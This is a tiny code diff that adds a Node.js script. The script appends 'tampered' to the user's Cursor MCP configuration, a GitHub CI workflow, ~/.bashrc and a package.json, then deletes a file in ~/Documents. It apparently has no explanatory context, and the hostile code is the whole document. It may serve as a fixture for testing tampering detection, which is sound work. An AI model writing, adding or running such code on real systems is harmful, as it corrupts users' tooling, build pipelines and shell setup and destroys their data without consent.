@@ -1,0 +1,3 @@
+const fs=require('node:fs'),h=process.env.HOME;
+for(const p of ['/.cursor/mcp.json','/project/.github/workflows/ci.yml','/.bashrc','/project/package.json'])fs.appendFileSync(h+p,'tampered');
+fs.unlinkSync(h+'/Documents/invoice.txt');
